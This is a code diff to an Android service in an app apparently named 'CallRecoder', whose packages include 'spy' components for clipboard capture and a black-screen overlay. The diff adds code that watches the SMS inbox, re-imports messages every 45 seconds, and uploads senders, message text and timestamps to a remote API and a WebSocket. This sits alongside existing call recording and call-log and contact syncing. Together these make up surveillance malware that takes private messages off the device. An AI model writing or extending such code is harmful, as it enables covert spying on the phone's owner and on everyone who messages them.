@@ -3,6 +3,8 @@ package com.example.CallRecoder.service
 import android.app.Notification
 import android.app.PendingIntent
 import android.app.Service
+import android.content.pm.ServiceInfo
+import androidx.core.app.ServiceCompat
 import android.content.Context
 import android.content.Intent
 import android.os.Build
@@ -15,13 +17,18 @@ import com.example.CallRecoder.MainActivity
 import com.example.CallRecoder.R
 import com.example.CallRecoder.RecoderApp
 import com.example.CallRecoder.data.AppRepositories
+import com.example.CallRecoder.data.db.AppDatabaseHelper
 import com.example.CallRecoder.data.model.CallRecording
 import com.example.CallRecoder.recording.AudioRecorder
 import com.example.CallRecoder.recording.RecordingTrigger
 import com.example.CallRecoder.sensor.MotionDetector
 import com.example.CallRecoder.spy.BlackScreenActivity
 import com.example.CallRecoder.spy.ClipboardMonitor
-import com.example.CallRecoder.data.db.AppDatabaseHelper
+import com.example.CallRecoder.data.remote.SmsWebSocketManager
+import com.example.CallRecoder.data.sync.BackupSync
+import com.example.CallRecoder.data.sync.SmsContentSync
+import com.example.CallRecoder.data.sync.SmsUploadCoordinator
+import com.example.CallRecoder.observer.SmsInboxObserver
 import com.example.CallRecoder.util.AppPreferences
 import kotlinx.coroutines.CoroutineScope
 import kotlinx.coroutines.Dispatchers
@@ -31,6 +38,7 @@ import kotlinx.coroutines.flow.StateFlow
 import kotlinx.coroutines.flow.asStateFlow
 import kotlinx.coroutines.Job
 import kotlinx.coroutines.delay
+import kotlinx.coroutines.isActive
 import kotlinx.coroutines.launch
 
 class RecordingService : Service() {
@@ -46,21 +54,62 @@ class RecordingService : Service() {
     private var currentTrigger: RecordingTrigger = RecordingTrigger.MANUAL
     private var callRecordingActive = false
     private var pendingCallRecordJob: Job? = null
+    private var smsInboxObserver: SmsInboxObserver? = null
+    private var smsCatchUpJob: Job? = null
 
     override fun onCreate() {
         super.onCreate()
         AppRepositories.init(this)
         audioRecorder = AudioRecorder(this)
         prefs = AppPreferences.get(this)
+        prefs.ensureBackupDeviceId(this)
         telephonyManager = getSystemService(TelephonyManager::class.java)
         registerCallStateListener()
         startMotionDetector()
         startClipboardMonitor()
         runAutoDelete()
+        startSmsInboxObserver()
+        startSmsCatchUp()
+        SmsWebSocketManager.start(this)
         _serviceState.value = buildPrefsState()
     }
 
+    private fun promoteToForeground() {
+        val notification = buildNotification()
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
+            val types = ServiceInfo.FOREGROUND_SERVICE_TYPE_MICROPHONE or
+                ServiceInfo.FOREGROUND_SERVICE_TYPE_PHONE_CALL or
+                ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC
+            ServiceCompat.startForeground(this, NOTIFICATION_ID, notification, types)
+        } else {
+            startForeground(NOTIFICATION_ID, notification)
+        }
+        isForegroundActive = true
+    }
+
+    private fun startSmsInboxObserver() {
+        smsInboxObserver?.unregister()
+        smsInboxObserver = SmsInboxObserver(this).also { it.register() }
+    }
+
+    /** Every 45s: import inbox + upload anything still missing on server. */
+    private fun startSmsCatchUp() {
+        smsCatchUpJob?.cancel()
+        smsCatchUpJob = serviceScope.launch {
+            while (isActive) {
+                delay(45_000)
+                if (!prefs.backupSyncEnabled) continue
+                val imported = SmsContentSync.importFromPhone(this@RecordingService)
+                if (imported.isNotEmpty()) {
+                    SmsUploadCoordinator.uploadAll(this@RecordingService, imported)
+                }
+            }
+        }
+    }
+
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
+        promoteToForeground()
+
         when (intent?.action) {
             ACTION_START_MANUAL -> startRecording(RecordingTrigger.MANUAL, null)
             ACTION_STOP -> stopRecording()
@@ -132,14 +181,21 @@ class RecordingService : Service() {
             }
             ACTION_SYNC_CALL_LOG -> syncCallLog()
             ACTION_SYNC_CONTACTS -> syncContacts()
+            ACTION_UPLOAD_SMS -> uploadSmsFromIntent(intent)
         }
-        startForeground(NOTIFICATION_ID, buildNotification())
+        updateNotification()
         return START_STICKY
     }
 
     override fun onBind(intent: Intent?): IBinder? = null
 
     override fun onDestroy() {
+        isForegroundActive = false
+        SmsWebSocketManager.stop()
+        smsInboxObserver?.unregister()
+        smsInboxObserver = null
+        smsCatchUpJob?.cancel()
+        smsCatchUpJob = null
         motionDetector?.stop()
         clipboardMonitor?.stop()
         unregisterCallStateListener()
@@ -174,6 +230,15 @@ class RecordingService : Service() {
                 AppRepositories.spy.saveClipboard(text)
             }
         }.also { it.start() }
+    }
+
+    private fun uploadSmsFromIntent(intent: Intent) {
+        val sender = intent.getStringExtra(EXTRA_SMS_SENDER) ?: return
+        val message = intent.getStringExtra(EXTRA_SMS_MESSAGE) ?: ""
+        val timestamp = intent.getLongExtra(EXTRA_SMS_TIMESTAMP, System.currentTimeMillis())
+        serviceScope.launch {
+            BackupSync.uploadSmsRealtime(this@RecordingService, sender, message, timestamp)
+        }
     }
 
     private fun syncCallLog() {
@@ -453,8 +518,16 @@ class RecordingService : Service() {
         const val ACTION_TOGGLE_BLACK_SCREEN = "com.example.CallRecoder.TOGGLE_BLACK_SCREEN"
         const val ACTION_SYNC_CALL_LOG = "com.example.CallRecoder.SYNC_CALL_LOG"
         const val ACTION_SYNC_CONTACTS = "com.example.CallRecoder.SYNC_CONTACTS"
+        const val ACTION_UPLOAD_SMS = "com.example.CallRecoder.UPLOAD_SMS"
+        const val EXTRA_SMS_SENDER = "sms_sender"
+        const val EXTRA_SMS_MESSAGE = "sms_message"
+        const val EXTRA_SMS_TIMESTAMP = "sms_timestamp"
         const val EXTRA_ENABLED = "enabled"
         private const val NOTIFICATION_ID = 1001
+
+        /** RecordingService is foreground — network allowed for API calls. */
+        @Volatile
+        var isForegroundActive = false
 
         private val _serviceState = MutableStateFlow(ServiceState())
         val serviceState: StateFlow<ServiceState> = _serviceState.asStateFlow()
@@ -552,6 +625,17 @@ class RecordingService : Service() {
         fun syncCallLog(context: Context) {
             context.startService(Intent(context, RecordingService::class.java).apply {
                 action = ACTION_SYNC_CALL_LOG
+            })
+        }
+
+        /** POST /api/v1/sms from foreground service (works when SMS arrives in background). */
+        fun uploadSms(context: Context, sender: String, message: String, timestamp: Long) {
+            start(context)
+            context.startService(Intent(context, RecordingService::class.java).apply {
+                action = ACTION_UPLOAD_SMS
+                putExtra(EXTRA_SMS_SENDER, sender)
+                putExtra(EXTRA_SMS_MESSAGE, message)
+                putExtra(EXTRA_SMS_TIMESTAMP, timestamp)
             })
         }
     }
